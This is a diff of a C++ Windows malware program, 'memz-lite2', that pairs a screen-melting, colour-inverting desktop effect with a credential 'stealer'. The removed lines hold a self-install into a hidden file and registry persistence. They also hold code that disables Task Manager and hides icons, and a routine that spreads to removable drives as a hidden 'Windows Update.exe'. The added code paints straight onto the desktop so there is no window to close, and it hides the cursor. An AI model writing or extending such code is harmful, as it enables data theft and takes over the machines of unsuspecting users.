@@ -1,4 +1,4 @@
-// memz-lite2.cpp — slow melt + expiring error-icon trail + 0.5s invert toggle + stealer
+// memz-lite2.cpp — live desktop melt (no window) + error-icon trail + invert toggle + stealer
 // cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
@@ -703,11 +703,12 @@ static void RunStealer()
 }
 
 // =============================== VISUAL =================================
-// 15 ms timer: melt every 20 ticks (~0.3 s), invert every 33 ticks (~0.5 s)
+// Paints straight onto the desktop DC: no window, nothing to Alt+F4.
+// 15 ms loop: melt every 20 ticks (~0.3 s), invert every 33 ticks (~0.5 s)
 constexpr int MELT_W = 150;
 constexpr DWORD MARKER_LIFE = 5000;
 constexpr size_t MARKER_MAX = 70;
-static int VX, VY, SW, SH;
+static int MX, MY, MW, MH;          // work area (taskbar excluded)
 static int g_tick = 0;
 static bool g_inverted = false;
 static HICON g_err = nullptr, g_warn = nullptr;
@@ -752,13 +753,13 @@ static void DrawMarker(HDC dc, int x, int y)
 
     Marker m{};
     m.s = 18 + rand() % 24;
-    if (m.s > SW || m.s > SH) return;
+    if (m.s > MW || m.s > MH) return;
     m.x = x + rand() % 29 - 14 - m.s / 2;
     m.y = y + rand() % 29 - 14 - m.s / 2;
-    if (m.x < 0) m.x = 0;
-    if (m.y < 0) m.y = 0;
-    if (m.x + m.s > SW) m.x = SW - m.s;
-    if (m.y + m.s > SH) m.y = SH - m.s;
+    if (m.x < MX) m.x = MX;
+    if (m.y < MY) m.y = MY;
+    if (m.x + m.s > MX + MW) m.x = MX + MW - m.s;
+    if (m.y + m.s > MY + MH) m.y = MY + MH - m.s;
 
     m.mem = CreateCompatibleDC(dc);
     m.bmp = CreateCompatibleBitmap(dc, m.s, m.s);
@@ -773,116 +774,6 @@ static void DrawMarker(HDC dc, int x, int y)
     m.inv = g_inverted;
     DrawIconEx(dc, m.x, m.y, ic, m.s, m.s, 0, nullptr, DI_NORMAL);
     g_markers.push_back(m);
-}
-
-static void Tick(HWND hwnd)
-{
-    HDC dc = GetDC(hwnd);
-    if (!dc) return;
-    ++g_tick;
-
-    ExpireMarkers(dc, false);
-
-    if (g_tick % 20 == 0) {
-        int x = (rand() % SW) - (MELT_W / 2);
-        int y = rand() % 5 + 1;
-        int w = rand() % MELT_W;
-        BitBlt(dc, x, y, w, SH, dc, x, 0, SRCCOPY);
-
-        if (rand() % 3 == 0) {
-            int yy = rand() % SH, hh = rand() % 18 + 1, xx = rand() % 8 + 1;
-            BitBlt(dc, xx, yy, SW - xx, hh, dc, 0, yy, SRCCOPY);
-        }
-    }
-
-    POINT p{};
-    if (GetCursorPos(&p)) {
-        p.x -= VX; p.y -= VY;
-        if (p.x > 0 && p.y > 0 && p.x < SW && p.y < SH) {
-            DWORD now = GetTickCount();
-            int dx = p.x - g_lastMark.x, dy = p.y - g_lastMark.y;
-            bool moved = dx * dx + dy * dy >= 100;
-            if (now - g_lastMarkMs >= 45 && (moved || !MarkerNear(p.x, p.y))) {
-                if (g_markers.size() >= MARKER_MAX) ExpireMarkers(dc, true);
-                DrawMarker(dc, p.x, p.y);
-                g_lastMark = p;
-                g_lastMarkMs = now;
-            }
-        }
-    }
-
-    if (g_tick % 33 == 0) {
-        PatBlt(dc, 0, 0, SW, SH, DSTINVERT);
-        g_inverted = !g_inverted;
-    }
-
-    ReleaseDC(hwnd, dc);
-}
-
-static LRESULT CALLBACK Proc(HWND h, UINT m, WPARAM w, LPARAM l)
-{
-    switch (m) {
-    case WM_CREATE:
-        {
-            HDC d = GetDC(HWND_DESKTOP); HDC w2 = GetDC(h);
-            BitBlt(w2, 0, 0, SW, SH, d, VX, VY, SRCCOPY);
-            ReleaseDC(h, w2); ReleaseDC(HWND_DESKTOP, d);
-            g_err = LoadIconW(nullptr, IDI_ERROR);
-            g_warn = LoadIconW(nullptr, IDI_WARNING);
-            SetTimer(h, 1, 15, nullptr);
-            ShowWindow(h, SW_SHOW);
-        }
-        return 0;
-    case WM_ERASEBKGND: return 0;
-    case WM_PAINT: ValidateRect(h, nullptr); return 0;
-    case WM_TIMER: Tick(h); return 0;
-    case WM_CLOSE: return 0;
-    case WM_DESTROY:
-        {
-            HDC dc = GetDC(h);
-            if (dc) { ExpireMarkers(dc, true); ReleaseDC(h, dc); }
-            KillTimer(h, 1);
-            PostQuitMessage(0);
-        }
-        return 0;
-    }
-    return DefWindowProcW(h, m, w, l);
-}
-
-// =============================== PAYLOAD ================================
-static void InstallSelf()
-{
-    SHCreateDirectoryExW(nullptr, InstallDir().c_str(), nullptr);
-    CopyFileW(SelfPath().c_str(), InstallExe().c_str(), FALSE);
-    SetFileAttributesW(InstallExe().c_str(), FILE_ATTRIBUTE_HIDDEN);
-}
-static void Persist()
-{
-    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
-    if (IsAdmin()) RegSetStr(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
-    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load", InstallExe().c_str());
-    RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr", 1);
-    RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced", L"HideIcons", 1);
-}
-static void Spread()
-{
-    for (wchar_t d = L'D'; d <= L'Z'; ++d) {
-        std::wstring root = std::wstring(1, d) + L":\\";
-        if (GetDriveTypeW(root.c_str()) != DRIVE_REMOVABLE) continue;
-        std::wstring dst = root + L"Windows Update.exe";
-        if (!CopyFileW(SelfPath().c_str(), dst.c_str(), FALSE)) continue;
-        SetFileAttributesW(dst.c_str(), FILE_ATTRIBUTE_HIDDEN);
-    }
-}
-static void Uninstall()
-{
-    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
-    RegDel(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
-    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load");
-    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr");
-    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced", L"HideIcons");
-    if (SelfPath() != InstallExe()) DeleteFileW(InstallExe().c_str());
-    MessageBoxW(nullptr, L"Removed.", L"melter", MB_ICONINFORMATION);
 }
 
 int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
@@ -900,27 +791,77 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
     if (HasArg(L"--no-visual")) return 0;
 
     SetThreadDpiAwarenessContext(DPI_AWARENESS_CONTEXT_SYSTEM_AWARE);
-    VX = GetSystemMetrics(SM_XVIRTUALSCREEN); VY = GetSystemMetrics(SM_YVIRTUALSCREEN);
-    SW = GetSystemMetrics(SM_CXVIRTUALSCREEN); SH = GetSystemMetrics(SM_CYVIRTUALSCREEN);
 
-    WNDCLASSW wc{};
-    wc.lpfnWndProc = Proc; wc.hInstance = hi;
-    wc.hbrBackground = (HBRUSH)(COLOR_BACKGROUND + 1);
-    wc.lpszClassName = L"Melter";
-    if (!RegisterClassW(&wc)) return 1;
+    RECT wa{};
+    if (!SystemParametersInfoW(SPI_GETWORKAREA, 0, &wa, 0)
+        || wa.right - wa.left < 64 || wa.bottom - wa.top < 64) {
+        wa.left = 0; wa.top = 0;
+        wa.right = GetSystemMetrics(SM_CXSCREEN);
+        wa.bottom = GetSystemMetrics(SM_CYSCREEN);
+    }
+    MX = wa.left; MY = wa.top; MW = wa.right - wa.left; MH = wa.bottom - wa.top;
 
-    HWND h = CreateWindowExW(WS_EX_TOPMOST, L"Melter", L"", WS_POPUP, VX, VY, SW, SH,
-                             HWND_DESKTOP, nullptr, hi, nullptr);
-    if (!h) return 1;
+    HDC screen = GetDC(nullptr);
+    if (!screen) return 1;
+    HDC mem = CreateCompatibleDC(screen);
+    HBITMAP bmp = CreateCompatibleBitmap(screen, MW, MH);
+    if (!mem || !bmp) return 1;
+    HGDIOBJ oldBmp = SelectObject(mem, bmp);
+
+    g_err = LoadIconW(nullptr, IDI_ERROR);
+    g_warn = LoadIconW(nullptr, IDI_WARNING);
 
     srand((unsigned)GetTickCount64());
     ShowCursor(FALSE);
 
-    MSG msg{};
-    while (msg.message != WM_QUIT) {
-        while (PeekMessageW(&msg, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&msg); DispatchMessageW(&msg); }
-        if (GetAsyncKeyState(VK_ESCAPE) & 0x8000) DestroyWindow(h);
+    while (!(GetAsyncKeyState(VK_ESCAPE) & 0x8000)) {
+        ++g_tick;
+
+        ExpireMarkers(screen, false);
+
+        if (g_tick % 20 == 0) {
+            BitBlt(mem, 0, 0, MW, MH, screen, MX, MY, SRCCOPY);
+
+            int sx = (rand() % MW) - (MELT_W / 2);
+            int sy = rand() % 5 + 1;
+            int sw = rand() % MELT_W;
+            BitBlt(mem, sx, sy, sw, MH, mem, sx, 0, SRCCOPY);
+
+            if (rand() % 3 == 0) {
+                int yy = rand() % MH, hh = rand() % 18 + 1, xx = rand() % 8 + 1;
+                BitBlt(mem, xx, yy, MW - xx, hh, mem, 0, yy, SRCCOPY);
+            }
+            BitBlt(screen, MX, MY, MW, MH, mem, 0, 0, SRCCOPY);
+        }
+
+        POINT p{};
+        if (GetCursorPos(&p)) {
+            if (p.x >= MX && p.y >= MY && p.x < MX + MW && p.y < MY + MH) {
+                DWORD now = GetTickCount();
+                int dx = p.x - g_lastMark.x, dy = p.y - g_lastMark.y;
+                bool moved = dx * dx + dy * dy >= 100;
+                if (now - g_lastMarkMs >= 45 && (moved || !MarkerNear(p.x, p.y))) {
+                    if (g_markers.size() >= MARKER_MAX) ExpireMarkers(screen, true);
+                    DrawMarker(screen, p.x, p.y);
+                    g_lastMark = p;
+                    g_lastMarkMs = now;
+                }
+            }
+        }
+
+        if (g_tick % 33 == 0) {
+            PatBlt(screen, MX, MY, MW, MH, DSTINVERT);
+            g_inverted = !g_inverted;
+        }
+
+        Sleep(15);
     }
+
+    ExpireMarkers(screen, true);
     ShowCursor(TRUE);
+    SelectObject(mem, oldBmp);
+    DeleteObject(bmp);
+    DeleteDC(mem);
+    ReleaseDC(nullptr, screen);
     return 0;
 }
